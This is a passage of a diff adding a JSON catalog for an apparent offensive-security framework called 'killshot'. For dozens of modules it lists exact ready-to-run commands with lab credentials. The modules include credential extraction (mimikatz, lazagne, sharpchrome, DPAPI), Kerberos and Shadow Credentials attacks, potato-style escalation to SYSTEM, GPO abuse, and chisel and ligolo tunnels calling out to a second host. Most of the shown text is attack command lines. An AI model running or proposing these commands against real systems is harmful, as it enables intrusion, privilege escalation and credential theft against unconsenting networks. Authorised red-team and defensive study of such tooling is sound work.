+        "admin",
+        "admin_password",
+        "service",
+        "service_password",
+        "reboot"
+      ],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M lab-setup execute --confirm-sensitive lab-setup"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot ssh TARGET -u ADMIN -p PASS -M lab-setup execute [--set user=NAME] [--set user_password=PASS] [--set admin=NAME] [--set admin_password=PASS] [--set service=NAME] [--set service_password=PASS] [--set reboot=true] --confirm-sensitive lab-setup",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "command",
+      "description": "Killshot runner-backed command execution with stdout/stderr capture",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "command"
+      ],
+      "optional_set_keys": [
+        "shell",
+        "result_file"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M command --set command='whoami /all'",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M command execute --set command='whoami /all'"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M command [generate|execute] [--set NAME=VALUE] [--tool-args 'ARGS']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "generic tool sample hides the module variable schema and required keys"
+      ]
+    },
+    {
+      "module": "rubeus",
+      "description": "Kerberos abuse toolkit",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "command",
+        "extra"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M rubeus",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M rubeus execute --confirm-sensitive rubeus"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M rubeus [generate|execute] [--set NAME=VALUE] [--tool-args 'ARGS']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "generic tool sample hides the module variable schema and required keys",
+        "execute path requires --confirm-sensitive but the catalog usage does not show it"
+      ]
+    },
+    {
+      "module": "sharphound",
+      "description": "BloodHound collector",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "collection",
+        "extra"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M sharphound",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M sharphound execute"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M sharphound [generate|execute] [--set NAME=VALUE] [--tool-args 'ARGS']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "generic tool sample hides the module variable schema and required keys"
+      ]
+    },
+    {
+      "module": "certify",
+      "description": "AD CS enumeration",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "command",
+        "extra"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M certify",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M certify execute"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M certify [generate|execute] [--set NAME=VALUE] [--tool-args 'ARGS']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "generic tool sample hides the module variable schema and required keys"
+      ]
+    },
+    {
+      "module": "seatbelt",
+      "description": "Host survey / privesc checks",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "group",
+        "extra"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M seatbelt",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M seatbelt execute"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M seatbelt [generate|execute] [--set NAME=VALUE] [--tool-args 'ARGS']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "generic tool sample hides the module variable schema and required keys"
+      ]
+    },
+    {
+      "module": "sharpdpapi",
+      "description": "DPAPI credential extraction",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "command",
+        "extra"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M sharpdpapi",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M sharpdpapi execute --confirm-sensitive sharpdpapi"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M sharpdpapi [generate|execute] [--set NAME=VALUE] [--tool-args 'ARGS']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "generic tool sample hides the module variable schema and required keys",
+        "execute path requires --confirm-sensitive but the catalog usage does not show it"
+      ]
+    },
+    {
+      "module": "sharpup",
+      "description": "Privilege escalation checks",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "command",
+        "extra"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M sharpup",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M sharpup execute"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M sharpup [generate|execute] [--set NAME=VALUE] [--tool-args 'ARGS']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "generic tool sample hides the module variable schema and required keys"
+      ]
+    },
+    {
+      "module": "sharpchrome",
+      "description": "Chrome credential extraction",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "command",
+        "extra"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M sharpchrome",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M sharpchrome execute --confirm-sensitive sharpchrome"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M sharpchrome [generate|execute] [--set NAME=VALUE] [--tool-args 'ARGS']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "generic tool sample hides the module variable schema and required keys",
+        "execute path requires --confirm-sensitive but the catalog usage does not show it"
+      ]
+    },
+    {
+      "module": "winpeas",
+      "description": "Windows privilege escalation scanner",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "args"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M winpeas",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M winpeas execute"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M winpeas [generate|execute] [--set NAME=VALUE] [--tool-args 'ARGS']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "generic tool sample hides the module variable schema and required keys"
+      ]
+    },
+    {
+      "module": "whisker",
+      "description": "Shadow Credentials attack",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "command",
+        "extra"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M whisker",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M whisker execute --confirm-sensitive whisker"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M whisker [generate|execute] [--set NAME=VALUE] [--tool-args 'ARGS']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "generic tool sample hides the module variable schema and required keys",
+        "execute path requires --confirm-sensitive but the catalog usage does not show it"
+      ]
+    },
+    {
+      "module": "krbrelayup",
+      "description": "Kerberos relay privilege escalation",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "command",
+        "extra"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M krbrelayup",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M krbrelayup execute --confirm-sensitive krbrelayup"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M krbrelayup [generate|execute] [--set NAME=VALUE] [--tool-args 'ARGS']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "generic tool sample hides the module variable schema and required keys",
+        "execute path requires --confirm-sensitive but the catalog usage does not show it"
+      ]
+    },
+    {
+      "module": "ligolo-agent",
+      "description": "Ligolo-ng tunneling agent (native PE)",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "connect"
+      ],
+      "optional_set_keys": [
+        "extra"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M ligolo-agent --set connect=192.0.2.20:11601",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M ligolo-agent execute --set connect=192.0.2.20:11601"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M ligolo-agent [generate|execute] [--set NAME=VALUE] [--tool-args 'ARGS']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "generic tool sample hides the module variable schema and required keys"
+      ]
+    },
+    {
+      "module": "chisel",
+      "description": "Chisel tunneling client (native PE)",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "server"
+      ],
+      "optional_set_keys": [
+        "mode",
+        "extra"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M chisel --set server=192.0.2.20:8080",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M chisel execute --set server=192.0.2.20:8080"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M chisel [generate|execute] [--set NAME=VALUE] [--tool-args 'ARGS']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "generic tool sample hides the module variable schema and required keys"
+      ]
+    },
+    {
+      "module": "mimikatz",
+      "description": "Credential extraction \u2014 SAM dump requires SYSTEM scheduled task",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "result_file",
+        "command"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M mimikatz",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M mimikatz execute --confirm-sensitive mimikatz"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M mimikatz [generate|execute] [--set NAME=VALUE] [--tool-args 'ARGS']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "generic tool sample hides the module variable schema and required keys",
+        "execute path requires --confirm-sensitive but the catalog usage does not show it"
+      ]
+    },
+    {
+      "module": "lazagne",
+      "description": "Multi-browser/app credential extraction",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "command",
+        "extra"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M lazagne",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M lazagne execute --confirm-sensitive lazagne"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M lazagne [generate|execute] [--set NAME=VALUE] [--tool-args 'ARGS']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "generic tool sample hides the module variable schema and required keys",
+        "execute path requires --confirm-sensitive but the catalog usage does not show it"
+      ]
+    },
+    {
+      "module": "runascs",
+      "description": "Runas with creds \u2014 no interactive session needed",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "username",
+        "password",
+        "command"
+      ],
+      "optional_set_keys": [
+        "extra"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M runascs --set username=operator --set password='ExampleRunasPassword1!' --set command='whoami /all'",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M runascs execute --set username=operator --set password='ExampleRunasPassword1!' --set command='whoami /all' --confirm-sensitive runascs"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M runascs [generate|execute] [--set NAME=VALUE] [--tool-args 'ARGS']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "generic tool sample hides the module variable schema and required keys",
+        "execute path requires --confirm-sensitive but the catalog usage does not show it"
+      ]
+    },
+    {
+      "module": "snaffler",
+      "description": "SMB share credential/secret file hunter",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "args"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M snaffler",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M snaffler execute --confirm-sensitive snaffler"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M snaffler [generate|execute] [--set NAME=VALUE] [--tool-args 'ARGS']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "generic tool sample hides the module variable schema and required keys",
+        "execute path requires --confirm-sensitive but the catalog usage does not show it"
+      ]
+    },
+    {
+      "module": "sqlrecon",
+      "description": "MSSQL enumeration and command execution",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "args"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M sqlrecon",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M sqlrecon execute --confirm-sensitive sqlrecon"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M sqlrecon [generate|execute] [--set NAME=VALUE] [--tool-args 'ARGS']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "generic tool sample hides the module variable schema and required keys",
+        "execute path requires --confirm-sensitive but the catalog usage does not show it"
+      ]
+    },
+    {
+      "module": "sharpgpoabuse",
+      "description": "GPO-based lateral movement / persistence",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "args"
+      ],
+      "optional_set_keys": [],
+      "exact_commands": {
+        "generate": "killshot generate -M sharpgpoabuse --set args='--help'",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M sharpgpoabuse execute --set args='--help' --confirm-sensitive sharpgpoabuse"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M sharpgpoabuse [generate|execute] [--set NAME=VALUE] [--tool-args 'ARGS']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "generic tool sample hides the module variable schema and required keys",
+        "execute path requires --confirm-sensitive but the catalog usage does not show it"
+      ]
+    },
+    {
+      "module": "adsearch",
+      "description": "Targeted LDAP queries (faster than SharpHound for single lookups)",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "filter",
+        "attributes",
+        "extra"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M adsearch",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M adsearch execute"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M adsearch [generate|execute] [--set NAME=VALUE] [--tool-args 'ARGS']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "generic tool sample hides the module variable schema and required keys"
+      ]
+    },
+    {
+      "module": "sigmapotato",
+      "description": "GodPotato-derived token impersonation with in-memory .NET support | Win8-11, Server 2012-2022 (requires SeImpersonatePrivilege or SeAssignPrimaryTokenPrivilege)",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "command"
+      ],
+      "optional_set_keys": [],
+      "exact_commands": {
+        "generate": "killshot generate -M sigmapotato --set command='whoami /all'",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M sigmapotato execute --set command='whoami /all' --confirm-sensitive sigmapotato"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M sigmapotato [generate|execute] --set command='COMMAND' --confirm-sensitive sigmapotato",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "printnotifypotato",
+      "description": "PrintNotify COM token impersonation | Win10/11, Server 2012-2022 (requires SeImpersonatePrivilege)",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "command"
+      ],
+      "optional_set_keys": [],
+      "exact_commands": {
+        "generate": "killshot generate -M printnotifypotato --set command='whoami /all'",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M printnotifypotato execute --set command='whoami /all' --confirm-sensitive printnotifypotato"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M printnotifypotato [generate|execute] --set command='COMMAND' --confirm-sensitive printnotifypotato",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "godpotato",
+      "description": "SeImpersonate\u2192SYSTEM via RPC | Win10/11, Server 2012-2022 (requires SeImpersonatePrivilege)",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "command"
+      ],
+      "optional_set_keys": [
+        "result_file"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M godpotato --set command='whoami /all'",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M godpotato execute --set command='whoami /all' --confirm-sensitive godpotato"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M godpotato [generate|execute] --set command='COMMAND' --confirm-sensitive godpotato",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "printspoofer",
+      "description": "SpoolFool \u2192 SYSTEM | Win10, Server 2016-2022 (requires SeImpersonatePrivilege)",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "command"
+      ],
+      "optional_set_keys": [],
+      "exact_commands": {
+        "generate": "killshot generate -M printspoofer --set command='whoami /all'",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M printspoofer execute --set command='whoami /all' --confirm-sensitive printspoofer"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M printspoofer [generate|execute] --set command='COMMAND' --confirm-sensitive printspoofer",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "juicypotatong",
+      "description": "COM hijack \u2192 SYSTEM, no BITS needed | Win10/11, Server 2019/2022 (requires SeImpersonatePrivilege)",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "command"
+      ],
+      "optional_set_keys": [],
+      "exact_commands": {
+        "generate": "killshot generate -M juicypotatong --set command='whoami /all'",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M juicypotatong execute --set command='whoami /all' --confirm-sensitive juicypotatong"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M juicypotatong [generate|execute] --set command='COMMAND' --confirm-sensitive juicypotatong",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "sweetpotato",
+      "description": "Multi-technique (EfsPotato+PrintSpoofer) \u2192 SYSTEM | Win10, Server 2016-2022 (requires SeImpersonatePrivilege)",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "command"
+      ],
+      "optional_set_keys": [
+        "result_file"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M sweetpotato --set command='whoami /all'",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M sweetpotato execute --set command='whoami /all' --confirm-sensitive sweetpotato"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M sweetpotato [generate|execute] --set command='COMMAND' --confirm-sensitive sweetpotato",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "badpotato",
+      "description": "Named pipe SeImpersonate \u2192 SYSTEM | Win10, Server 2016-2019 (requires SeImpersonatePrivilege)",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "command"
+      ],
+      "optional_set_keys": [],
+      "exact_commands": {
+        "generate": "killshot generate -M badpotato --set command='whoami /all'",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M badpotato execute --set command='whoami /all' --confirm-sensitive badpotato"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M badpotato [generate|execute] --set command='COMMAND' --confirm-sensitive badpotato",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "efspotato",
+      "description": "EFS RPC \u2192 SYSTEM | Win10, Server 2016-2019 (requires SeImpersonatePrivilege)",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "command"
+      ],
+      "optional_set_keys": [],
+      "exact_commands": {
+        "generate": "killshot generate -M efspotato --set command='whoami /all'",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M efspotato execute --set command='whoami /all' --confirm-sensitive efspotato"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M efspotato [generate|execute] --set command='COMMAND' --confirm-sensitive efspotato",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    }
+  ],
+  "parser_validation": [
+    {
+      "module": "inventory",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "smb-shares",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "smb-sessions",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "smb-spider",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "smb-dir",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "smb-get",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "smb-script-canary",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "smb-callback-lnk",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "smb-put",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "smb-delete",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "rdp-shell",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "rdp-exec",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "ldap-users",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "ldap-module",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "bloodhound-collect",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "ad-writable",
+      "action": "execute",
+      "parser_valid": true,
